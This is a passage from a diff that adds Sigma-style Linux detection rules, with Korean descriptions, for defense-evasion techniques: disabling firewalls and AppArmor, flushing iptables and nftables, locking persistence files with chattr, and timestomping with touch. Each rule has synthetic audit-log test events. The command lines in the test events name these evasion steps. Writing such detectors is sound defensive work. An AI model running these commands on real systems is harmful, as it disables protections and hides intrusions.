+        type=PATH msg=audit(1764706770.110:8110): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706770.110:8110):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl disable --now apparmor'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706777.111:8111): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8111 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="aa-status" exe="/usr/sbin/aa-status" key="exec"
+        type=EXECVE msg=audit(1764706777.111:8111): argc=1 a0="aa-status"
+        type=CWD msg=audit(1764706777.111:8111): cwd="/root"
+        type=PATH msg=audit(1764706777.111:8111): item=0 name="/usr/sbin/aa-status" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706777.111:8111):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706784.112:8112): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8112 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706784.112:8112): argc=3 a0="systemctl" a1="reload" a2="apparmor"
+        type=CWD msg=audit(1764706784.112:8112): cwd="/root"
+        type=PATH msg=audit(1764706784.112:8112): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706784.112:8112):
+- key: lnx-ufw-disable
+  title: UFW 방화벽 끄기
+  description: ufw disable 로 서버 방화벽을 껐다. 외부에서 서버의 모든 포트에 접근할 수 있게 되며, 백도어 포트를 열기 전에 하는 경우가 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.004]
+  falsepositives: [관리자의 일시적인 방화벽 문제 해결]
+  detection:
+    sel: {CommandLine|contains: ufw disable}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706791.113:8113): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8113 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706791.113:8113): argc=3 a0="/usr/bin/python3" a1="/usr/sbin/ufw" a2="disable"
+        type=CWD msg=audit(1764706791.113:8113): cwd="/root"
+        type=PATH msg=audit(1764706791.113:8113): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706791.113:8113):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/ufw disable'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/ufw status verbose'}
+    - audit: |-
+        type=SYSCALL msg=audit(1764706798.114:8114): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8114 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706798.114:8114): argc=4 a0="/usr/bin/python3" a1="/usr/sbin/ufw" a2="allow" a3="443/tcp"
+        type=CWD msg=audit(1764706798.114:8114): cwd="/root"
+        type=PATH msg=audit(1764706798.114:8114): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706798.114:8114):
+- key: lnx-iptables-flush
+  title: iptables 방화벽 규칙 전체 삭제
+  description: iptables/ip6tables -F(--flush) 로 방화벽 규칙을 지웠다. 방화벽이 사실상 꺼진다. (도커·fail2ban 등이 자기 체인을 지우는 경우는 제외)
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.004]
+  falsepositives: [방화벽 스크립트가 규칙을 지우고 바로 다시 적용하는 경우]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:iptables|ip6tables|iptables-legacy|iptables-nft|ip6tables-legacy)(?=\s|$).*(?:\s-F|\s--flush)(?:\s|$)'}
+    filter:
+      CommandLine|contains: [DOCKER, f2b-, KUBE-, CNI-, cali-, ufw-]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706805.115:8115): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8115 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xtables-nft-mul" exe="/usr/sbin/xtables-nft-multi" key="exec"
+        type=EXECVE msg=audit(1764706805.115:8115): argc=2 a0="iptables" a1="-F"
+        type=CWD msg=audit(1764706805.115:8115): cwd="/root"
+        type=PATH msg=audit(1764706805.115:8115): item=0 name="/usr/sbin/xtables-nft-multi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706805.115:8115):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/iptables -t nat -F'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706812.116:8116): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8116 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xtables-nft-mul" exe="/usr/sbin/xtables-nft-multi" key="exec"
+        type=EXECVE msg=audit(1764706812.116:8116): argc=3 a0="iptables" a1="-L" a2="-n"
+        type=CWD msg=audit(1764706812.116:8116): cwd="/root"
+        type=PATH msg=audit(1764706812.116:8116): item=0 name="/usr/sbin/xtables-nft-multi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706812.116:8116):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706819.117:8117): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8117 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xtables-nft-mul" exe="/usr/sbin/xtables-nft-multi" key="exec"
+        type=EXECVE msg=audit(1764706819.117:8117): argc=5 a0="iptables" a1="-t" a2="nat" a3="-F" a4="DOCKER"
+        type=CWD msg=audit(1764706819.117:8117): cwd="/root"
+        type=PATH msg=audit(1764706819.117:8117): item=0 name="/usr/sbin/xtables-nft-multi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706819.117:8117):
+- key: lnx-iptables-policy-accept
+  title: iptables 기본 정책을 모두 허용으로 변경
+  description: iptables -P INPUT ACCEPT 처럼 기본 정책을 허용으로 바꿨다. 규칙 삭제와 함께 쓰면 방화벽이 완전히 무력화된다.
+  level: low
+  tags: [attack.defense_evasion, attack.t1562.004]
+  falsepositives: [방화벽 초기화 스크립트]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:iptables|ip6tables|iptables-legacy|iptables-nft)(?=\s|$).*\s-P\s+INPUT\s+ACCEPT'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706826.118:8118): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8118 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xtables-nft-mul" exe="/usr/sbin/xtables-nft-multi" key="exec"
+        type=EXECVE msg=audit(1764706826.118:8118): argc=4 a0="iptables" a1="-P" a2="INPUT" a3="ACCEPT"
+        type=CWD msg=audit(1764706826.118:8118): cwd="/root"
+        type=PATH msg=audit(1764706826.118:8118): item=0 name="/usr/sbin/xtables-nft-multi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706826.118:8118):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706833.119:8119): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8119 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xtables-nft-mul" exe="/usr/sbin/xtables-nft-multi" key="exec"
+        type=EXECVE msg=audit(1764706833.119:8119): argc=4 a0="iptables" a1="-P" a2="INPUT" a3="DROP"
+        type=CWD msg=audit(1764706833.119:8119): cwd="/root"
+        type=PATH msg=audit(1764706833.119:8119): item=0 name="/usr/sbin/xtables-nft-multi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706833.119:8119):
+- key: lnx-nft-flush-ruleset
+  title: nftables 방화벽 규칙 전체 삭제
+  description: nft flush ruleset 으로 nftables 방화벽 규칙을 통째로 지웠다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.004]
+  falsepositives: [nftables.conf 를 다시 읽는 스크립트(파일 첫 줄의 flush ruleset 은 명령줄에 나타나지 않음)]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:nft)(?=\s|$).*flush\s+ruleset'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706840.120:8120): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8120 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nft" exe="/usr/sbin/nft" key="exec"
+        type=EXECVE msg=audit(1764706840.120:8120): argc=3 a0="nft" a1="flush" a2="ruleset"
+        type=CWD msg=audit(1764706840.120:8120): cwd="/root"
+        type=PATH msg=audit(1764706840.120:8120): item=0 name="/usr/sbin/nft" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706840.120:8120):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/sbin/nft flush ruleset'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706847.121:8121): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8121 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nft" exe="/usr/sbin/nft" key="exec"
+        type=EXECVE msg=audit(1764706847.121:8121): argc=3 a0="nft" a1="list" a2="ruleset"
+        type=CWD msg=audit(1764706847.121:8121): cwd="/root"
+        type=PATH msg=audit(1764706847.121:8121): item=0 name="/usr/sbin/nft" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706847.121:8121):
+- key: lnx-firewall-service-stop-cmd
+  title: 방화벽 서비스 중지 명령
+  description: systemctl/service 로 firewalld·ufw·nftables·netfilter-persistent 서비스를 멈추거나 껐다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.004]
+  falsepositives: [관리자의 일시적인 문제 해결]
+  detection:
+    sel:
+      CommandLine|contains: [systemctl, 'service ']
+    sel_a:
+      CommandLine|contains: [' stop', ' disable', ' mask']
+    sel_s:
+      CommandLine|contains: [firewalld, ufw, nftables, netfilter-persistent, iptables.service]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706854.122:8122): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8122 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706854.122:8122): argc=3 a0="systemctl" a1="stop" a2="firewalld"
+        type=CWD msg=audit(1764706854.122:8122): cwd="/root"
+        type=PATH msg=audit(1764706854.122:8122): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706854.122:8122):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl disable --now ufw'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706861.123:8123): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8123 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706861.123:8123): argc=3 a0="systemctl" a1="status" a2="ufw"
+        type=CWD msg=audit(1764706861.123:8123): cwd="/root"
+        type=PATH msg=audit(1764706861.123:8123): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706861.123:8123):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706868.124:8124): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8124 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706868.124:8124): argc=3 a0="systemctl" a1="restart" a2="nftables"
+        type=CWD msg=audit(1764706868.124:8124): cwd="/root"
+        type=PATH msg=audit(1764706868.124:8124): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706868.124:8124):
+- key: lnx-chattr-immutable-persistence-file
+  title: 지속 실행 파일을 변경 불가(chattr +i)로 잠금
+  description: chattr +i/+a 로 cron·authorized_keys·ld.so.preload·시스템 프로그램 폴더 같은 파일을 지울 수도 고칠 수도 없게 잠갔다. 채굴기·백도어가 관리자의 정리를 막을 때 쓴다.
+  level: high
+  tags: [attack.defense_evasion, attack.persistence, attack.t1222.002]
+  detection:
+    sel: {Image|endswith: /chattr, CommandLine|re: '\s\+[aiA-Z]*[ia]'}
+    sel_p:
+      CommandLine|contains: [/etc/ld.so.preload, /etc/cron, /var/spool/cron, authorized_keys, /etc/rc.local, /etc/systemd/, /usr/bin/, /usr/sbin/, /bin/, /sbin/, /tmp/, /dev/shm/, /var/tmp/,
+        /etc/profile, .bashrc]
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706875.125:8125): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8125 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706875.125:8125): argc=3 a0="chattr" a1="+i" a2="/root/.ssh/authorized_keys"
+        type=CWD msg=audit(1764706875.125:8125): cwd="/root"
+        type=PATH msg=audit(1764706875.125:8125): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706875.125:8125):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/chattr +ia /etc/cron.d/sysupdate'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706882.126:8126): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8126 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706882.126:8126): argc=3 a0="chattr" a1="+i" a2="/etc/resolv.conf"
+        type=CWD msg=audit(1764706882.126:8126): cwd="/root"
+        type=PATH msg=audit(1764706882.126:8126): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706882.126:8126):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706889.127:8127): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8127 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706889.127:8127): argc=3 a0="chattr" a1="-i" a2="/etc/resolv.conf"
+        type=CWD msg=audit(1764706889.127:8127): cwd="/root"
+        type=PATH msg=audit(1764706889.127:8127): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706889.127:8127):
+- key: lnx-chattr-remove-immutable-system
+  title: 시스템 파일의 변경 불가 속성 해제 (chattr -i)
+  description: chattr -i/-a 로 cron·authorized_keys·ld.so.preload·시스템 프로그램의 보호 속성을 풀었다. 잠긴 파일을 고쳐 백도어를 심기 직전 단계로 자주 보인다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1222.002]
+  detection:
+    sel: {Image|endswith: /chattr, CommandLine|re: '\s-[aiA-Z]*[ia]'}
+    sel_p:
+      CommandLine|contains: [/etc/ld.so.preload, /etc/cron, /var/spool/cron, authorized_keys, /usr/bin/, /usr/sbin/, /bin/, /sbin/, /etc/passwd]
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706896.128:8128): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8128 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706896.128:8128): argc=3 a0="chattr" a1="-ia" a2="/root/.ssh/authorized_keys"
+        type=CWD msg=audit(1764706896.128:8128): cwd="/root"
+        type=PATH msg=audit(1764706896.128:8128): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706896.128:8128):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706903.129:8129): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8129 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706903.129:8129): argc=3 a0="chattr" a1="-i" a2="/usr/bin/crontab"
+        type=CWD msg=audit(1764706903.129:8129): cwd="/root"
+        type=PATH msg=audit(1764706903.129:8129): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706903.129:8129):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706910.130:8130): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8130 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chattr" exe="/usr/bin/chattr" key="exec"
+        type=EXECVE msg=audit(1764706910.130:8130): argc=3 a0="chattr" a1="-i" a2="/etc/resolv.conf"
+        type=CWD msg=audit(1764706910.130:8130): cwd="/root"
+        type=PATH msg=audit(1764706910.130:8130): item=0 name="/usr/bin/chattr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706910.130:8130):
+- key: lnx-touch-reference-timestomp
+  title: 다른 파일 시간으로 파일 시간 위조 (touch -r)
+  description: touch -r/--reference 로 시스템 폴더나 웹 폴더 파일의 수정 시간을 다른 파일과 똑같이 맞췄다. 새로 심은 악성 파일을 오래된 정상 파일처럼 보이게 하는 수법이다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1070.006]
+  detection:
+    sel:
+      Image|endswith: /touch
+      CommandLine|contains: [' -r ', --reference, ' -cr ']
+    sel_p:
+      CommandLine|contains: [/bin/, /sbin/, /lib/, /lib64/, /etc/, /var/www/, /usr/share/nginx/, /srv/]
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706917.131:8131): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8131 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706917.131:8131): argc=4 a0="touch" a1="-r" a2="/usr/bin/ls" a3="/usr/bin/lsx"
+        type=CWD msg=audit(1764706917.131:8131): cwd="/root"
+        type=PATH msg=audit(1764706917.131:8131): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706917.131:8131):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706924.132:8132): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8132 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706924.132:8132): argc=4 a0="touch" a1="-r" a2="index.php" a3="/var/www/html/wp-includes/class-wp-cache.php"
+        type=CWD msg=audit(1764706924.132:8132): cwd="/var/www/html"
+        type=PATH msg=audit(1764706924.132:8132): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706924.132:8132):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706931.133:8133): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8133 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706931.133:8133): argc=4 a0="touch" a1="-r" a2="a.txt" a3="b.txt"
+        type=CWD msg=audit(1764706931.133:8133): cwd="/home/alice"
+        type=PATH msg=audit(1764706931.133:8133): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706931.133:8133):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706938.134:8134): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8134 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706938.134:8134): argc=2 a0="touch" a1="/var/www/html/maintenance.flag"
+        type=CWD msg=audit(1764706938.134:8134): cwd="/root"
+        type=PATH msg=audit(1764706938.134:8134): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706938.134:8134):
+- key: lnx-touch-set-old-timestamp
+  title: 시스템·웹 폴더 파일의 시간을 임의 날짜로 변경
+  description: touch -t/-d 로 시스템 프로그램이나 웹 폴더 파일의 시간을 특정 날짜로 바꿨다. 침입 후 바꾼 파일을 감추려는 시간 위조일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1070.006]
+  detection:
+    sel: {Image|endswith: /touch, CommandLine|re: '\s(?:-[acm]*[td]|--date)[\s=]'}
+    sel_p:
+      CommandLine|contains: [/bin/, /sbin/, /lib/, /lib64/, /var/www/, /etc/]
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706945.135:8135): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8135 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706945.135:8135): argc=4 a0="touch" a1="-t" a2="202001011200" a3="/usr/sbin/sshd2"
+        type=CWD msg=audit(1764706945.135:8135): cwd="/root"
+        type=PATH msg=audit(1764706945.135:8135): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706945.135:8135):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706952.136:8136): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8136 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706952.136:8136): argc=4 a0="touch" a1="-d" a2="2021-03-04" a3="/var/www/html/up.php"
+        type=CWD msg=audit(1764706952.136:8136): cwd="/root"
+        type=PATH msg=audit(1764706952.136:8136): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706952.136:8136):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706959.137:8137): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8137 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
+        type=EXECVE msg=audit(1764706959.137:8137): argc=4 a0="touch" a1="-d" a2=3220646179732061676F a3="/tmp/testfile"
+        type=CWD msg=audit(1764706959.137:8137): cwd="/root"
+        type=PATH msg=audit(1764706959.137:8137): item=0 name="/usr/bin/touch" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706959.137:8137):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706966.138:8138): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8138 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="touch" exe="/usr/bin/touch" key="exec"
